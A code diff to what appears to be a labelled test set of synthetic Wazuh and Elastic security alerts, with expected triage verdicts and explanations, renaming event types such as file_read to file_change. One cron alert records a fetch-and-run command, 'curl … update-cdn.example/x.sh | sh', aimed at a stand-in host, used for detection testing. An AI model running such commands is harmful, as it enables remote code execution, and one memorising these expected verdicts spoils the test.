@@ -15,20 +15,20 @@ PHISH = "login-secure-acme.example"  # strong (0.85)
 D("wz_ssh_success_after_brute", "wazuh", "ssh_bruteforce", "malicious", "high", "true_positive",
   "Dozens of failures from one internet source then a successful root-adjacent login on an internet-facing server is the textbook "
   "brute-force-success pattern: probable account takeover, same-day response.",
-  [e("sshd: brute force trying to get access to the system", "auth_failure", 0, ["T1110"], "medium", host="web-02", user="deploy", ip=SPRAY, rule_level=10, failed_auth_count=60),
+  [e("sshd: brute force trying to get access to the system", "auth_failed", 0, ["T1110"], "medium", host="web-02", user="deploy", ip=SPRAY, rule_level=10, failed_auth_count=60),
    e("sshd: authentication success after repeated failures", "auth_success_after_failures", 14, ["T1078"], "high", host="web-02", user="deploy", ip=SPRAY, rule_level=12)],
   [asset("host", "web-02", 70)], [SPRAY])
 D("wz_ssh_fail_only_internet", "wazuh", "ssh_bruteforce", "malicious", "low", "true_positive",
   "Internet background brute force that never succeeded against a hardened host: real hostile traffic but no foothold, low priority.",
-  [e("sshd: brute force trying to get access to the system", "auth_failure", 0, ["T1110"], "medium", host="web-03", user="root", ip="192.0.2.31", rule_level=10, failed_auth_count=25)],
+  [e("sshd: brute force trying to get access to the system", "auth_failed", 0, ["T1110"], "medium", host="web-03", user="root", ip="192.0.2.31", rule_level=10, failed_auth_count=25)],
   [asset("host", "web-03", 50)])
 D("wz_ssh_typo_user", "wazuh", "ssh_bruteforce", "routine", "informational", "false_positive",
   "Two failed logins for a real user a minute apart is a typo, not an attack.",
-  [e("sshd: authentication failed", "auth_failure", 0, sev="low", host="app-07", user="erin", ip="10.0.8.14", rule_level=5, failed_auth_count=2)],
+  [e("sshd: authentication failed", "auth_failed", 0, sev="low", host="app-07", user="erin", ip="10.0.8.14", rule_level=5, failed_auth_count=2)],
   [asset("host", "app-07", 40)])
 D("wz_ssh_invalid_users_only", "wazuh", "ssh_bruteforce", "malicious", "low", "true_positive",
   "Guessing non-existent login names (test, oracle, admin) from outside: automated scanning, no valid account involved.",
-  [e("sshd: Attempt to login using a non-existent user", "auth_failure", i, ["T1110"], "low", host="web-04", user=u, ip="192.0.2.77", rule_level=6, failed_auth_count=1) for i, u in enumerate(("test", "oracle", "admin", "ubuntu"), 1)],
+  [e("sshd: Attempt to login using a non-existent user", "auth_failed", i, ["T1110"], "low", host="web-04", user=u, ip="192.0.2.77", rule_level=6, failed_auth_count=1) for i, u in enumerate(("test", "oracle", "admin", "ubuntu"), 1)],
   [asset("host", "web-04", 55)])
 D("wz_sudo_root_change", "wazuh", "privilege", "benign_lookalike", "informational", "benign_true_positive",
   "sudo to root by the patching service account inside the approved maintenance window with a change ticket.",
@@ -37,21 +37,21 @@ D("wz_sudo_root_change", "wazuh", "privilege", "benign_lookalike", "informationa
 D("wz_sudo_unknown_user_shell", "wazuh", "privilege", "malicious", "high", "true_positive",
   "An interactive root shell opened by a user who has no admin role, minutes after a new SSH key appeared: privilege escalation on a production host.",
   [e("sudo: unauthorized root shell", "process_start", 0, ["T1548.003"], "high", host="db-prod-03", user="intern-q", rule_level=12, privileged=False),
-   e("authorized_keys modified", "file_modify", 2, ["T1098.004"], "high", host="db-prod-03", user="intern-q", rule_level=9)],
+   e("authorized_keys modified", "file_change", 2, ["T1098.004"], "high", host="db-prod-03", user="intern-q", rule_level=9)],
   [asset("host", "db-prod-03", 90)])
 
 # ---- file integrity / system tampering
 D("wz_fim_passwd_modified", "wazuh", "fim", "malicious", "high", "true_positive",
   "/etc/passwd gained a UID 0 account outside any change record: a classic persistence backdoor.",
-  [e("Integrity checksum changed: /etc/passwd", "file_modify", 0, ["T1136.001"], "high", host="srv-app-01", user="root", rule_level=12, path="/etc/passwd", new_uid0=True)],
+  [e("Integrity checksum changed: /etc/passwd", "file_change", 0, ["T1136.001"], "high", host="srv-app-01", user="root", rule_level=12, path="/etc/passwd", new_uid0=True)],
   [asset("host", "srv-app-01", 70)])
 D("wz_fim_config_ansible", "wazuh", "fim", "benign_lookalike", "informational", "benign_true_positive",
   "Config file checksum changed by the configuration-management agent during its scheduled run.",
-  [e("Integrity checksum changed: /etc/nginx/nginx.conf", "file_modify", 0, sev="low", host="web-05", user="ansible", rule_level=7, scheduled_maintenance=True, change_ticket="CHG-2210")],
+  [e("Integrity checksum changed: /etc/nginx/nginx.conf", "file_change", 0, sev="low", host="web-05", user="ansible", rule_level=7, scheduled_maintenance=True, change_ticket="CHG-2210")],
   [asset("host", "web-05", 50)])
 D("wz_fim_webshell", "wazuh", "fim", "malicious", "critical", "true_positive",
   "A new PHP file with eval(base64_decode) dropped in the web root of an internet-facing server followed by outbound C2: active compromise.",
-  [e("New file in web root: /var/www/html/.cache.php", "file_create", 0, ["T1505.003"], "high", host="web-01", user="www-data", rule_level=12, internet_facing=True),
+  [e("New file in web root: /var/www/html/.cache.php", "file_change", 0, ["T1505.003"], "high", host="web-01", user="www-data", rule_level=12, internet_facing=True),
    e("Outbound connection from web server process", "network_conn", 3, ["T1071.001"], "high", host="web-01", user="www-data", ip=C2, rule_level=10)],
   [asset("host", "web-01", 85)], [C2])
 D("wz_rootcheck_rootkit", "wazuh", "rootkit", "malicious", "high", "true_positive",
@@ -64,11 +64,11 @@ D("wz_rootcheck_fp_dev", "wazuh", "rootkit", "routine", "low", "false_positive",
   [asset("host", "dev-ws-14", 20)])
 D("wz_av_malware_cleaned", "wazuh", "malware", "malicious", "medium", "true_positive",
   "AV quarantined a known commodity trojan on a workstation immediately; no execution or lateral activity seen.",
-  [e("Malware detected and quarantined", "file_create", 0, ["T1204.002"], "medium", host="ws-081", user="gina", rule_level=9, file_hash="44d88612fea8a8f36de82e1278abb02f", action="quarantined")],
+  [e("Malware detected and quarantined", "file_change", 0, ["T1204.002"], "medium", host="ws-081", user="gina", rule_level=9, file_hash="44d88612fea8a8f36de82e1278abb02f", action="quarantined")],
   [asset("host", "ws-081", 35)])
 D("wz_av_eicar", "wazuh", "malware", "benign_lookalike", "informational", "benign_true_positive",
   "EICAR antivirus test string used by IT to verify the endpoint agent.",
-  [e("EICAR test file detected", "file_create", 0, sev="low", host="ws-test-02", user="svc-it", rule_level=5, file_name="eicar.com", authorized_scan=True)],
+  [e("EICAR test file detected", "file_change", 0, sev="low", host="ws-test-02", user="svc-it", rule_level=5, file_name="eicar.com", authorized_scan=True)],
   [asset("host", "ws-test-02", 10)])
 D("wz_av_ransomware_blocked", "wazuh", "malware", "malicious", "high", "true_positive",
   "Ransomware dropper blocked at execution: no encryption happened, but the host and user need immediate attention.",
@@ -137,7 +137,7 @@ D("wz_win_sched_task_backup", "wazuh", "persistence", "benign_lookalike", "infor
 D("wz_linux_cron_unknown", "wazuh", "persistence", "malicious", "high", "true_positive",
   "A new root cron job piping a script from update-cdn.example (listed by the feed at confidence 0.6) to sh, with no owner recorded: persistence. "
   "[Adjudicated after the blind review: first pass was medium/insufficient_evidence and overlooked the intel match.]",
-  [e("Cron: new job added for root", "file_modify", 0, ["T1053.003"], "medium", host="srv-batch-04", user="root", rule_level=8, command_line="curl -s http://update-cdn.example/x.sh | sh")],
+  [e("Cron: new job added for root", "file_change", 0, ["T1053.003"], "medium", host="srv-batch-04", user="root", rule_level=8, command_line="curl -s http://update-cdn.example/x.sh | sh")],
   [asset("host", "srv-batch-04", 60)], [STAGE])
 D("wz_ps_encoded_sccm", "wazuh", "powershell", "benign_lookalike", "informational", "benign_true_positive",
   "Encoded PowerShell launched by the software-deployment agent from its own process tree during a deployment window.",
@@ -158,8 +158,8 @@ D("wz_lolbin_certutil_certs", "wazuh", "lolbin", "benign_lookalike", "informatio
   [asset("host", "pki-adm-01", 60)])
 D("wz_canary_file_modified", "wazuh", "ransomware", "malicious", "critical", "true_positive",
   "A ransomware canary file was renamed and thousands of files followed within a minute on a file server.",
-  [e("Canary file modified", "file_modify", 0, ["T1486"], "critical", host="fs-05", user="svc-share", rule_level=14, decoy_tripped=True),
-   e("Mass file rename to .enc extension", "file_modify", 1, ["T1486"], "critical", host="fs-05", user="svc-share", rule_level=14)],
+  [e("Canary file modified", "file_change", 0, ["T1486"], "critical", host="fs-05", user="svc-share", rule_level=14, decoy_tripped=True),
+   e("Mass file rename to .enc extension", "file_change", 1, ["T1486"], "critical", host="fs-05", user="svc-share", rule_level=14)],
   [asset("host", "fs-05", 85)])
 D("wz_lsass_defender", "wazuh", "credential_access", "benign_lookalike", "low", "false_positive",
   "The endpoint protection engine itself reading LSASS memory for scanning: signed vendor process, no follow-on activity.",
@@ -198,7 +198,7 @@ D("el_ransom_behaviour_prevented", "elastic", "ransomware", "malicious", "high",
   [asset("host", "ws-215", 40)])
 D("el_ransom_encrypting_dc", "elastic", "ransomware", "malicious", "critical", "true_positive",
   "Encryption in progress on a domain controller share: business-ending impact.",
-  [e("Ransomware behaviour detected", "file_modify", 0, ["T1486"], "critical", host="dc-02", user="SYSTEM", source_risk_score=99, action="detected", outcome="success"),
+  [e("Ransomware behaviour detected", "file_change", 0, ["T1486"], "critical", host="dc-02", user="SYSTEM", source_risk_score=99, action="detected", outcome="success"),
    e("Volume shadow copies deleted", "process_start", 1, ["T1490"], "critical", host="dc-02", user="SYSTEM", source_risk_score=99)],
   [asset("host", "dc-02", 98)])
 D("el_office_child_cmd", "elastic", "execution", "malicious", "medium", "true_positive",
@@ -212,7 +212,7 @@ D("el_installer_spawns_cmd", "elastic", "execution", "benign_lookalike", "inform
 D("el_defender_disabled", "elastic", "defense_evasion", "malicious", "high", "true_positive",
   "Real-time protection turned off by a script immediately before a download.",
   [e("Windows Defender real-time protection disabled", "config_change", 0, ["T1562.001"], "high", host="ws-225", user="sven", source_risk_score=73),
-   e("Executable downloaded to temp", "file_create", 1, ["T1105"], "medium", host="ws-225", user="sven", source_risk_score=47, url="http://update-cdn.example/p.exe")],
+   e("Executable downloaded to temp", "file_change", 1, ["T1105"], "medium", host="ws-225", user="sven", source_risk_score=47, url="http://update-cdn.example/p.exe")],
   [asset("host", "ws-225", 40)], [STAGE])
 D("el_defender_exclusion_it", "elastic", "defense_evasion", "benign_lookalike", "informational", "benign_true_positive",
   "AV exclusion added by the endpoint-management tool for a developer build directory per a ticket.",
@@ -233,14 +233,14 @@ D("el_dll_sideload_signed", "elastic", "execution", "malicious", "high", "true_p
   [asset("host", "ws-230", 45)], [C2])
 D("el_backup_reads_many_files", "elastic", "ransomware_lookalike", "benign_lookalike", "informational", "benign_true_positive",
   "The backup agent reading hundreds of thousands of files during its nightly job: trips 'mass file access' but is the expected pattern.",
-  [e("High-volume file read", "file_read", 0, sev="medium", host="fs-06", user="svc-backup", source_risk_score=47, scheduled_maintenance=True, anomaly_score=0.7)],
+  [e("High-volume file read", "file_change", 0, sev="medium", host="fs-06", user="svc-backup", source_risk_score=47, scheduled_maintenance=True, anomaly_score=0.7)],
   [asset("host", "fs-06", 70)])
 D("el_host_isolated_by_edr", "elastic", "response", "routine", "low", "benign_true_positive",
   "An analyst isolated the host from the console after triage: audit record of a response action.",
   [e("Host isolation started", "response_action", 0, sev="low", host="ws-240", user="soc-l2", source_risk_score=10)], [asset("host", "ws-240", 30)])
 D("el_malware_prevented_pua", "elastic", "malware", "malicious", "low", "true_positive",
   "Potentially unwanted adware blocked at download; no execution.",
-  [e("Malware prevented (PUA)", "file_create", 0, sev="low", host="ws-245", user="tess", source_risk_score=21, action="prevented")], [asset("host", "ws-245", 20)])
+  [e("Malware prevented (PUA)", "file_change", 0, sev="low", host="ws-245", user="tess", source_risk_score=21, action="prevented")], [asset("host", "ws-245", 20)])
 D("el_malware_executed_server", "elastic", "malware", "malicious", "high", "true_positive",
   "Known loader executed on an application server and made an outbound connection.",
   [e("Malware detected - not prevented", "process_start", 0, ["T1204.002"], "critical", host="app-srv-09", user="svc-app", source_risk_score=99, action="detected"),
@@ -263,6 +263,6 @@ D("el_screen_capture_helpdesk", "elastic", "collection", "benign_lookalike", "in
   [asset("host", "ws-250", 25)])
 D("el_credential_manager_dump", "elastic", "credential_access", "malicious", "high", "true_positive",
   "Browser credential store read by an unsigned process followed by an outbound POST to a flagged domain.",
-  [e("Credentials read from browser store", "file_read", 0, ["T1555.003"], "high", host="ws-255", user="wade", source_risk_score=73, binary_signed=False),
+  [e("Credentials read from browser store", "file_change", 0, ["T1555.003"], "high", host="ws-255", user="wade", source_risk_score=73, binary_signed=False),
    e("Outbound POST to flagged domain", "network_conn", 2, ["T1041"], "high", host="ws-255", user="wade", domain=PHISH, source_risk_score=60)],
   [asset("host", "ws-255", 40)], [PHISH])
